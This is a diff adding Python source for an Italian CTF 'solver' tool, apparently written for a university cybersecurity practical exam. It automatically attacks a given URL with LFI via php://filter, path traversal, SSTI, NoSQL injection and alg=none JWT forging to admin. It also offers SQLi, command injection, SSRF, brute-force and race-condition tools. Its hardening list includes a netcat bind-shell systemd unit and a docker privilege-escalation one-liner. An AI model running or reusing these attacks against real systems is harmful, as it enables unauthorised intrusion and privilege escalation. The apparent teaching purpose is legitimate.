+                   f"B, K = '{bu}', '{k}'",
+                   "def g(v): return U.urlopen(B+'?'+P.urlencode({K:v})).read().decode('utf-8','replace')",
+                   "src = g('php://filter/convert.base64-encode/resource=index.php')  # LFI sorgente",
+                   "for m in re.findall(r'[A-Za-z0-9+/]{40,}={0,2}', src):",
+                   "    try: print(base64.b64decode(m).decode('utf-8','replace'))",
+                   "    except Exception: pass",
+                   "# traversal: g('../../../../etc/passwd') ; SSTI: g('{{7*7}}') ; NoSQL: K+'[$ne]'"],
+            "run": lambda got: (attack_lfi(start, inv, got),
+                                attack_ssti(start, inv, got),
+                                attack_type_juggle(start, inv, got),
+                                attack_inject(inv, got)),
+            "chrome": ["cambia il parametro nella barra degli indirizzi",
+                       "Network: tasto destro -> 'Edit and Resend' per rimandarlo modificato",
+                       "il sorgente base64 di php://filter: Console  atob('<base64>')"]})
+
+    jwtc = next((c for c in _cj if (c.value or "").startswith("eyJ")
+                 and (c.value or "").count(".") >= 2), None)
+    if jwtc:
+        try:
+            _claims = json.loads(b64d(jwtc.value.split(".")[1]))
+        except Exception:
+            _claims = {"user": "admin"}
+        _claims.update({"is_admin": True, "admin": True, "role": "admin"})
+        alts.append({"t": f"Token JWT  (cookie {jwtc.name})",
+            "term": [f"./solver jwt '{jwtc.value}'",
+                     "forgia alg=none (nessuna firma) o HS256 con chiave debole (secret/password)"],
+            "py": ["import base64, json",
+                   "e = lambda o: base64.urlsafe_b64encode(json.dumps(o,separators=(',',':'))"
+                   ".encode()).rstrip(b'=').decode()",
+                   f"tok = e({{'alg':'none','typ':'JWT'}})+'.'+e({_claims!r})+'.'",
+                   f"print('{jwtc.name}='+tok)   # rimetti questo cookie e ricarica"],
+            "run": lambda got: attack_jwt(start, got),
+            "chrome": ["jwt.io: incolla il token, cambia i claim (is_admin:true, role:admin)",
+                       "Application -> Cookies: rimetti il token modificato, poi F5"]})
+
+    alts.append({"t": "Metodo HTTP / header della risposta",
+        "term": [f"curl -i '{base}'                 (leggi TUTTI gli header)",
+                 f"curl -i -X FLAG '{base}'          (metodo custom: 'e tutto una convenzione')",
+                 f"curl -i -X OPTIONS '{base}'       (metodi permessi)"],
+        "py": ["import urllib.request as U",
+               f"r = U.urlopen(U.Request('{base}', method='FLAG'))   # metodo custom",
+               "print(r.status); print(r.read().decode())"],
+        "run": lambda got: _try_methods(base, got),
+        "chrome": ["Network: clic sulla richiesta -> 'Response Headers'",
+                   "Network: 'Edit and Resend' e cambia il Method"]})
+    alts.append({"t": "Link e file nascosti (sorgenti, backup, .git)",
+        "term": [f"./solver spider '{url}'",
+                 f"curl -s '{base}robots.txt'   e apri i path elencati",
+                 f"curl -s '{base}.git/HEAD'    (se c'e': repo esposto)"],
+        "run": lambda got: (discover_paths(start, pages, got), _robots(base)),
+        "chrome": ["Sources: guarda l'albero dei file a sinistra",
+                   "barra indirizzi:  /robots.txt  /index.php.bak  /?source"]})
+    return alts
+
+
+_CMD0 = ("curl", "./solver", "echo", "for", "grep", "python3", "base64", "mount", "find")
+
+
+def _print_alt(i, a):
+    """Passi dell'alternativa scelta: Terminale e Chrome DevTools, pronti da incollare."""
+    print(f"\n--- {i}) {a['t']} ---")
+    print("  TERMINALE (copia-incolla):")
+    for s in a["term"]:
+        pre = "$ " if (s.split() or [""])[0] in _CMD0 else "  "
+        print(f"    {pre}{s}")
+    if a.get("py"):
+        print("  PYTHON (urllib, pronto da incollare/consegnare):")
+        for s in a["py"]:
+            print(f"    | {s}")
+    print("  CHROME DevTools (F12 - Console / Elements / Network, copia-incolla):")
+    for s in a["chrome"]:
+        print(f"    > {s}")
+
+
+def t_auto(url=None):
+    """Analizza l'URL per TIPOLOGIA: discovery -> inventario input -> attacchi per
+    tecnica. Output pulito: SOLO la flag se trovata, altrimenti il menu guidato."""
+    url = url if url is not None else ask("URL del sito da attaccare: ")
+    if not url:
+        return
+    if not re.match(r'^https?://', url):
+        url = "http://" + url
+    _cj.clear()
+    SEEN.clear()
+    AUTHED.clear()
+    _SHOWN.clear()
+    TRACE.clear()                      # ogni analisi riparte pulita (comandi/script)
+    print(f"\n[*] analizzo {url} ...")
+    pages, flags, frags = crawl(url)
+    if not pages:
+        print("[-] nessuna risposta (prova http/https, o il sito e' spento)")
+        return
+    inv = inventory(pages)
+    srv = pages[0]["headers"].get("Server", "")
+    vprint(f"[{pages[0]['status']}] pagine {len(pages)} | cookie {len(inv['cookies'])} | "
+           f"param {len(inv['params'])} | form {len(inv['forms'])}"
+           + (f" | {srv}" if srv else ""))
+    got = set(flags)
+    for f in flags:
+        if f not in _SHOWN:
+            _SHOWN.add(f)
+            print(f"\n  [FLAG] {f}")
+    if not got:
+        _auto_solve(url, inv, pages, got)
+    if not got:
+        asm = _assemble_flag(frags)              # flag spezzata in pezzi -> ricomponi
+        if asm:
+            got.add(asm)
+            print(f"\n  [FLAG] {asm}   (ricomposta dai pezzi nella pagina)")
+    if got:
+        print("\n[+] fatto: flag trovata (qui sopra).")
+        _solved_menu()
+        return
+
+    # non risolta -> SOLO il menu numerato guidato
+    cand = list(dict.fromkeys(c for _, b in SEEN for c in _broad_flags(b)))
+    alts = _alternatives(url, AUTHED or inv, frags, cand, pages)
+    _guided_menu(alts, "web")
+
+
+def _solved_menu():
+    """Flag trovata in automatico: permetti comunque di vedere/salvare/editare lo
+    script dei comandi usati (il consegnabile solve.sh)."""
+    if not TRACE:
+        return
+    if not sys.stdin.isatty():         # non interattivo: mostra e salva da solo
+        dump_trace()
+        save_script()
+        return
+    while True:
+        c = ask(f"\n t=vedi i comandi usati ({len(TRACE)})  |  s=salva solve.sh  |  "
+                "e=edita  |  0=fine > ")
+        if c in ("0", ""):
+            break
+        if c == "t":
+            dump_trace()
+        elif c == "s":
+            save_script()
+        elif c == "e":
+            edit_script()
+        else:
+            print(" scelta non valida")
+
+
+def _guided_menu(alts, mode):
+    """Stampa il menu numerato pulito e gestisce il loop di azioni (comune a web e
+    hardening): numero=passi, t=comandi fatti, s=salva script, e=edita, r=pagine."""
+    print("\nNessuna flag in automatico — scegli una pista: il tool PROVA da solo a"
+          "\narrivare alla flag e ti mostra ogni richiesta (scrivi il numero):\n")
+    for i, a in enumerate(alts, 1):
+        tag = "" if a.get("run") else "   (solo passi manuali)"
+        print(f"  {i:>2}. {a['t']}{tag}")
+    if not sys.stdin.isatty():         # non interattivo: stampa tutti i passi e basta
+        for i, a in enumerate(alts, 1):
+            _print_alt(i, a)
+        return
+    extra = "  |  r=pagine viste" if mode == "web" else ""
+    while True:
+        c = ask(f"\n numero=PROVA la pista (o passi)  |  t=comandi fatti  |  "
+                f"s=salva solve.sh  |  e=edita{extra}  |  0=esci > ")
+        if c in ("0", ""):
+            break
+        if c == "t":
+            dump_trace()
+        elif c == "s":
+            save_script()
+        elif c == "e":
+            edit_script()
+        elif c == "r" and mode == "web":
+            _dump_seen()
+        elif c.isdigit() and 1 <= int(c) <= len(alts):
+            _guided_try(int(c), alts[int(c) - 1])
+        else:
+            print(" scelta non valida")
+
+
+def _guided_try(i, a):
+    """ESEGUE la pista scelta dal vivo contro il sito: mostra ogni richiesta reale e,
+    se funziona, stampa la flag. Se non basta, mostra i comandi veri tentati + i passi
+    manuali. E' questo che porta davvero alla flag, non il copia-incolla generico."""
+    global LIVE, VERBOSE
+    if not a.get("run"):
+        _print_alt(i, a)               # voce senza esecuzione: solo guida manuale
+        return
+    print(f"\n--- {i}) {a['t']} — eseguo le prove (ogni riga '->' e' una richiesta reale) ---")
+    got = set()
+    _SHOWN.clear()                     # cosi' la flag viene ristampata anche se gia' vista
+    n0, LIVE, VERBOSE = len(TRACE), True, True
+    try:
+        a["run"](got)
+    except Exception as e:
+        print(f"      (errore durante le prove: {e})")
+    finally:
+        LIVE = VERBOSE = False
+    if got:
+        for f in got:
+            print(f"\n  [+++] FLAG TROVATA: {f}")
+        print("  (salva lo script con 's' per la consegna)")
+        return
+    tried = TRACE[n0:]
+    print(f"\n  nessuna flag da questa pista ({len(tried)} richieste provate). "
+          "Comandi REALI tentati sul sito (copia-incolla, adattali a mano):")
+    for note, cmd in tried[-8:]:
+        print(f"    $ {cmd}")
+    print("  Se neanche a mano esce, apri i passi manuali qui sotto:")
+    _print_alt(i, a)
+
+
+HARDEN = {
+    "ESERCIZI PROVA PRATICA (prof) -> vedi HARDENING.md": [
+        ("alice ALL=(ALL) /usr/bin/nmap  # in sudoers.d (visudo -f)", "sudo: un solo comando permesso"),
+        ("alice ALL=(ALL) /usr/bin/nmap, !/usr/bin/nmap ^.*-p.*$", "sudo: nmap ma NON con -p (regex, sudo 1.9.10+)"),
+        ("find / -type f -perm -4000 2>/dev/null", "tutti i SUID"),
+        ("find / -type f -perm -2000 2>/dev/null", "tutti i SGID"),
+        ("ExecStart=/bin/sh -c 'rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc -l -p 4444 >/tmp/f'",
+         "unit systemd bind-shell (nc openbsd, FIFO); connetti: nc <IP> 4444"),
+        ("apt install libpam-pwquality; pwquality.conf: minlen=8 ucredit=-1 lcredit=-1 ocredit=-1",
+         "PAM: min 8 + maiusc/minusc/simboli"),
+        ("grub-mkpasswd-pbkdf2; 40_custom: set superusers=root + password_pbkdf2 root <hash>; update-grub",
+         "password GRUB (voci --unrestricted per boot normale)"),
+        ("chown root:root /var/log && chmod 700 /var/log", "/var/log solo root"),
+        ("logger ALL=(root) NOPASSWD: /usr/bin/cat /var/log/*  # sudoers.d",
+         "utente che fa cat dei log ma non admin"),
+        ("lsof +D /var/log", "processi con fd aperto in /var/log"),
+        ("docker run --rm -it -v /:/host alpine chroot /host sh", "privesc via gruppo docker (root sull'host)"),
+        ("find /home -type f -perm -0002 2>/dev/null", "file in home scrivibili da tutti"),
+        ("find /home -type d -perm -0002 2>/dev/null", "cartelle in home scrivibili da tutti"),
+        ("useradd -m bob; passwd bob; chage -M 1 bob", "password che scade ogni giorno"),
+        ("iptables -P INPUT DROP; -A INPUT -i lo -j ACCEPT; -A INPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT; -A INPUT -p tcp --dport 22 -j ACCEPT",
+         "firewall: solo SSH (22)"),
+        ("-A INPUT -p tcp -s 1.2.3.4 --dport 22 -j ACCEPT ; -A INPUT -p tcp -m multiport --dports 80,443 -j ACCEPT",
+         "SSH solo da 1.2.3.4 + web (80,443) da ovunque"),
+        ("iptables -P OUTPUT DROP; -A OUTPUT -o lo -j ACCEPT; -A OUTPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT; -A INPUT -p tcp -m multiport --dports 80,443 -j ACCEPT",
+         "blocca navigazione in uscita ma web server risponde"),
+        ("-A INPUT -p tcp --dport 22 -j ACCEPT ; -A INPUT -p tcp -m multiport --dports 80,443 -j ACCEPT",
+         "firewall: solo SSH (22) + web (80,443)"),
+    ],
+    "SSH & snapshot (setup esame, da fare per primo)": [
+        ("sudo apt install -y openssh-server && sudo systemctl enable --now ssh", "sulla target: attiva sshd"),
+        ("ssh-keygen -t ed25519 -f ~/.ssh/esame; ssh-copy-id -i ~/.ssh/esame.pub utente@IP", "chiave + copia (dal desktop)"),
+        ("ssh -i ~/.ssh/esame utente@IP   # poi: tmux", "entra e lavora in sessione persistente"),
+        ("ssh -i ~/.ssh/esame -L 8080:localhost:80 utente@IP", "tunnel: web interno -> http://localhost:8080"),
+        ("scp -i ~/.ssh/esame solve.sh utente@IP:~/", "porta i file (consegne/script)"),
+        ("VBoxManage snapshot VM take pre | virsh snapshot-create-as VM pre | lxc snapshot C pre",
+         "SNAPSHOT dall'hypervisor PRIMA di modificare"),
+        ("sudo apt install -y etckeeper; sudo etckeeper commit 'stato iniziale'",
+         "se sei solo dentro: versiona /etc (git) per tornare indietro"),
+        ("sudo cp /etc/sudoers /etc/sudoers.bak; sudo visudo -c", "backup + verifica prima di toccare sudoers"),
+    ],
+    "permessi & SUID": [
+        ("find / -perm -4000 -type f 2>/dev/null", "binari SUID (candidati a privesc)"),
+        ("find / -perm -2000 -type f 2>/dev/null", "binari SGID"),
+        ("find / -perm -0002 -type f -not -path '/proc/*' 2>/dev/null", "file scrivibili da tutti"),
+        ("chmod u-s <file>", "togli il bit SUID da un binario pericoloso"),
+        ("chmod o-w <file>", "togli la scrittura agli 'altri'"),
+        ("find / \\( -nouser -o -nogroup \\) 2>/dev/null", "file senza proprietario"),
+    ],
+    "utenti & password": [
+        ("awk -F: '($3==0){print $1}' /etc/passwd", "account con UID 0 (solo root dovrebbe)"),
+        ("awk -F: '($2==\"\"){print $1}' /etc/shadow", "account senza password"),
+        ("passwd -l <user>", "blocca un account"),
+        ("usermod -s /usr/sbin/nologin <user>", "nega la shell a un account di servizio"),
+        ("chage -M 90 <user>", "scadenza password a 90 giorni"),
+    ],
+    "SSH (/etc/ssh/sshd_config)": [
+        ("PermitRootLogin no", "niente login diretto di root"),
+        ("PasswordAuthentication no", "solo chiavi, no password"),
+        ("PermitEmptyPasswords no", "vieta password vuote"),
+        ("systemctl restart ssh", "applica le modifiche"),
+    ],
+    "firewall (netfilter/iptables)": [
+        ("iptables -P INPUT DROP; iptables -P FORWARD DROP", "policy di default: nega"),
+        ("iptables -A INPUT -i lo -j ACCEPT", "permetti il loopback"),
+        ("iptables -A INPUT -m state --state ESTABLISHED,RELATED -j ACCEPT", "permetti le risposte"),
+        ("iptables -A INPUT -p tcp --dport 22 -j ACCEPT", "permetti SSH in ingresso"),
+        ("iptables -L -n -v", "mostra le regole attuali"),
+    ],
+    "servizi & porte": [
+        ("ss -tulpn", "porte in ascolto e processo che le apre"),
+        ("systemctl list-unit-files --state=enabled", "servizi avviati al boot"),
+        ("systemctl disable --now <servizio>", "disabilita e ferma un servizio inutile"),
+    ],
+    "kernel/sysctl (/etc/sysctl.conf, poi sysctl -p)": [
+        ("kernel.randomize_va_space=2", "ASLR attivo"),
+        ("net.ipv4.tcp_syncookies=1", "anti SYN flood"),
+        ("net.ipv4.conf.all.rp_filter=1", "anti IP spoofing"),
+        ("net.ipv4.conf.all.accept_redirects=0", "ignora ICMP redirect"),
+        ("net.ipv4.ip_forward=0", "no forwarding se non e' un router"),
+    ],
+    "log & audit": [
+        ("journalctl -p err -b", "errori dall'ultimo avvio"),
+        ("grep -iE 'failed|invalid' /var/log/auth.log", "tentativi di accesso falliti"),
+        ("last; lastb", "accessi riusciti / falliti"),
+        ("apt-get install -y auditd && systemctl enable --now auditd", "audit di sistema"),
+    ],
+    "sudo & privilegi (visudo)": [
+        ("grep -vE '^#|^$' /etc/sudoers; ls -l /etc/sudoers.d/", "chi puo' fare sudo"),
+        ("grep -r NOPASSWD /etc/sudoers /etc/sudoers.d/", "sudo senza password (pericoloso)"),
+        ("visudo", "modifica sicura dei sudoers (toglie NOPASSWD / ALL=ALL di troppo)"),
+    ],
+    "aggiornamenti & patch": [
+        ("apt-get update && apt-get -y upgrade", "applica le patch di sicurezza"),
+        ("apt-get install -y unattended-upgrades", "aggiornamenti automatici"),
+        ("dpkg -l | grep -i telnet", "pacchetti insicuri da rimuovere (telnet, rsh, ...)"),
+        ("apt-get purge -y telnetd rsh-server", "rimuovi servizi in chiaro"),
+    ],
+    "cron & job pianificati": [
+        ("ls -la /etc/cron* /var/spool/cron/crontabs 2>/dev/null", "job pianificati"),
+        ("for u in $(cut -f1 -d: /etc/passwd); do crontab -lu $u 2>/dev/null; done", "crontab per utente"),
+        ("find /etc/cron* -perm -0002 2>/dev/null", "cron scrivibili da tutti (privesc)"),
+    ],
+    "PAM & policy password (/etc/login.defs)": [
+        ("apt-get install -y libpam-pwquality", "regole di complessita' password"),
+        ("minlen=12 dcredit=-1 ucredit=-1 ocredit=-1  # in /etc/security/pwquality.conf", "password robuste"),
+        ("PASS_MAX_DAYS 90 / PASS_MIN_DAYS 1  # in /etc/login.defs", "scadenza password"),
+        ("auth required pam_tally2.so deny=5 unlock_time=900  # lockout", "blocco dopo 5 tentativi"),
+    ],
+    "filesystem & mount (/etc/fstab)": [
+        ("mount | grep -E '/tmp|/var/tmp|/dev/shm'", "opzioni di mount attuali"),
+        ("nodev,nosuid,noexec  # opzioni per /tmp /var/tmp /dev/shm in /etc/fstab", "monta senza exec/suid"),
+        ("umask 027  # in /etc/profile", "file nuovi non leggibili dagli altri"),
+    ],
+    "anti-bruteforce (fail2ban)": [
+        ("apt-get install -y fail2ban && systemctl enable --now fail2ban", "banna gli IP che falliscono il login"),
+        ("fail2ban-client status sshd", "stato del jail SSH"),
+    ],
+    "core dump & limiti": [
+        ("* hard core 0  # in /etc/security/limits.conf", "niente core dump"),
+        ("fs.suid_dumpable=0  # sysctl", "no core dei binari SUID"),
+    ],
+    "banner & avvisi legali": [
+        ("echo 'Accesso riservato agli utenti autorizzati.' > /etc/issue.net",
+         "banner di avviso pre-login"),
+        ("Banner /etc/issue.net  # in sshd_config", "mostra il banner su SSH"),
+    ],
+    "sincronizzazione oraria": [
+        ("timedatectl set-ntp true", "ora sincronizzata (log coerenti)"),
+        ("apt-get install -y chrony && systemctl enable --now chrony", "client NTP"),
+    ],
+}
+
+
+def _harden_show(sel):
+    """Stampa i comandi dei topic scelti e li aggiunge allo script (senza duplicati)."""
+    for k in sel:
+        print(f"\n## {k}")
+        for cmd, desc in HARDEN[k]:
+            print(f"  {cmd}")
+            print(f"      # {desc}")
+            if (f"hardening: {k} - {desc}", cmd) not in TRACE:
+                TRACE.append((f"hardening: {k} - {desc}", cmd))
+
+
+def t_harden(topic=None):
+    """Sezione HARDENING: cheat-sheet Debian per gli esercizi di sicurezza del
+    sistema. I comandi mostrati entrano nello script consegnabile (t/s/e)."""
+    keys = list(HARDEN)
+    if topic is not None:                         # da CLI: ./solver harden [topic] -> stampa
+        if topic and topic.isdigit() and 1 <= int(topic) <= len(keys):
+            _harden_show([keys[int(topic) - 1]])
+        elif topic:
+            _harden_show([k for k in keys if topic.lower() in k.lower()] or keys)
+        else:
+            _harden_show(keys)
+        return
+    if not sys.stdin.isatty():
+        _harden_show(keys)
+        return
+    TRACE.clear()                                 # ogni sessione hardening ha il suo script
+    while True:
+        print("\n=== HARDENING del sistema (Debian) ===")
+        for i, k in enumerate(keys, 1):
+            print(f"  {i:>2}. {k}")
+        print("   a. TUTTI gli argomenti")
+        c = ask("\n numero=mostra i comandi  |  a=tutti  |  t=comandi finora  |  "
+                "s=salva solve.sh  |  e=edita solve.sh  |  0=indietro > ")
+        if c in ("0", ""):
+            break
+        if c == "a":
+            _harden_show(keys)
+        elif c == "t":
+            dump_trace()
+        elif c == "s":
+            save_script()
+        elif c == "e":
+            edit_script()
+        elif c.isdigit() and 1 <= int(c) <= len(keys):
+            _harden_show([keys[int(c) - 1]])
+        else:
+            print(" scelta non valida")
+
+
+TOOLS = [
+    ("auto", "Analisi automatica completa (URL -> tutto)", t_auto),
+    ("sqli", "SQL Injection", t_sqli),
+    ("xss", "XSS riflessa", t_xss),
+    ("cmdi", "Command Injection", t_cmdi),
+    ("lfi", "File Disclosure / LFI / Path Traversal", t_lfi),
+    ("ssrf", "SSRF", t_ssrf),
+    ("csrf", "CSRF (PoC + rilevazione)", t_csrf),
+    ("brute", "Brute Force / Credential Guessing", t_bruteforce),
+    ("redir", "Catena di redirect (hop + Location)", t_redir),
+    ("spider", "Spider same-origin (link, commenti, flag)", t_spider),
+    ("req", "Replay/tamper richiesta (metodo, header, body)", t_req),
+    ("timing", "Timing attack (confronto char-by-char, es. time-is-key)", t_timing),
+    ("jwt", "JWT: decodifica e riforgia (none / HS256)", t_jwt),
+    ("cookie", "Cookie / Session / JWT", t_cookie),
+    ("race", "Race Condition / Timing", t_race),
+    ("decode", "Decoder / Encoder", t_decoder),
+    ("recon", "Recon / Information Disclosure", t_recon),
+    ("scan", "Network Scan (TCP)", t_scan),
+    ("harden", "Hardening sistema (sezione dedicata)", t_harden),
+]
+CLI = {name: fn for name, _, fn in TOOLS}
+LABEL = {name: label for name, label, _ in TOOLS}
+
+# quando usare ogni tool (la guida "quale per cosa")
+HINTS = {
+    "auto": "parti SEMPRE da qui: analizza l'URL e ti dice cosa provare",
+    "recon": "header, commenti, path nascosti, metodi",
+    "spider": "sito 'vuoto': segue i link e raccoglie tutto",
+    "scan": "quali porte TCP sono aperte",
+    "sqli": "login o query con un parametro: bypass / UNION / blind",
+    "cmdi": "un parametro finisce in un comando di sistema",
+    "lfi": "un parametro e' un percorso di file (leggi /etc/passwd, sorgenti)",
+    "ssrf": "il server scarica un URL che gli passi tu",
+    "xss": "un input torna nella pagina senza filtro",
+    "csrf": "form POST senza token: PoC + rilevazione",
+    "cookie": "cookie/sessione: ispeziona e riforgia",
+    "jwt": "token JWT: decodifica e riforgia (none / HS256 con chiave debole)",
+    "req": "rimanda la richiesta a modo tuo (prezzo/ruolo, IDOR, metodo)",
+    "redir": "ti rimbalza con 3xx: vedi ogni hop e cosa c'e' nel mezzo",
+    "brute": "login o PIN: prova una lista / tutti i PIN",
+    "race": "la stessa azione ripetuta in parallelo (race condition)",
+    "decode": "stringa codificata (base64 annidato, hex, rot13, url)",
+    "harden": "i 2 esercizi di hardening: comandi Linux pronti da copiare",
+}
+
+# menu raggruppato per categoria
+GROUPS = [
+    ("Analisi (comincia da qui)", ["auto", "recon", "spider", "scan"]),
+    ("Injection", ["sqli", "cmdi", "lfi"]),
+    ("SSRF / XSS / CSRF", ["ssrf", "xss", "csrf"]),
+    ("Sessioni e token", ["cookie", "jwt"]),
+    ("Logica, richieste, brute", ["req", "redir", "brute", "race", "decode"]),
+    ("Hardening di sistema", ["harden"]),
+]
+
+
+def home():
+    """TUI principale: scegli l'attacco a un sito web (con URL) o l'hardening."""
+    while True:
+        print("\n" + "=" * 48)
+        print("                 CYSEC  SOLVER")
+        print("   prova pratica Cybersecurity P1 - Roma Tre")
+        print("=" * 48)
+        print("  1. Attacca un sito WEB         (inserisci l'URL)")
+        print("  2. HARDENING / sicurezza del sistema")
+        print("  3. Strumenti singoli (avanzato)")
+        print("  0. Esci")
+        c = ask("\n scegli > ")
+        if c in ("0", ""):
+            break
+        try:
+            if c == "1":
+                t_auto()
+            elif c == "2":
+                t_harden()
+            elif c == "3":
+                menu()
+            else:
+                print(" scelta non valida")
+        except (KeyboardInterrupt, EOFError):
+            print("\n(interrotto)")
+
+
+def menu():
+    order = [n for _, names in GROUPS for n in names]
+    while True:
+        print("\n=== Strumenti singoli ===  (diretto: ./solver <tool> [url])")
+        i = 0
+        for cat, names in GROUPS:
+            print(f"\n {cat}")
+            for n in names:
+                i += 1
+                print(f"  {i:>2}. {LABEL[n]}  [{n}]")
+                print(f"       -> {HINTS[n]}")
+        print("\n   0. Esci")
+        c = ask("> ")
+        if c in ("0", ""):
+            break
+        if c.isdigit() and 1 <= int(c) <= len(order):
+            TRACE.clear()
+            try:
+                CLI[order[int(c) - 1]]()
+            except (KeyboardInterrupt, EOFError):
+                print("\n(interrotto)")
+            dump_trace()
+        else:
+            print("scelta non valida")
+
+
+def usage():
+    print("Uso: ./solver                 TUI (web / hardening)")
+    print("     ./solver <url>           analisi web automatica diretta")
+    print("     ./solver harden          hardening di sistema")
+    print("     ./solver <tool> [url]    un tool singolo")
+    for cat, names in GROUPS:
+        print(f"\n {cat}")
+        for n in names:
+            print(f"   {n:<8} {HINTS[n]}")
+
+
+if __name__ == "__main__":
+    try:
+        if len(sys.argv) > 1:
+            name = sys.argv[1]
+            # se il 1o argomento e' un URL (o host), analisi automatica diretta
+            if name not in CLI and (re.match(r'^https?://', name) or "." in name or ":" in name):
+                t_auto(name)   # il TRACE resta a parte: si vede col comando 't' nel menu
+                sys.exit(0)
+            fn = CLI.get(name)
+            if not fn:
+                usage()
+                sys.exit(2)
+            fn(*sys.argv[2:])
+            if fn not in (t_auto, t_harden):   # questi gestiscono il TRACE da se'
+                dump_trace()
+        else:
+            home()
+    except TypeError:
+        usage()
+        sys.exit(2)
+    except (KeyboardInterrupt, EOFError):
+        print()
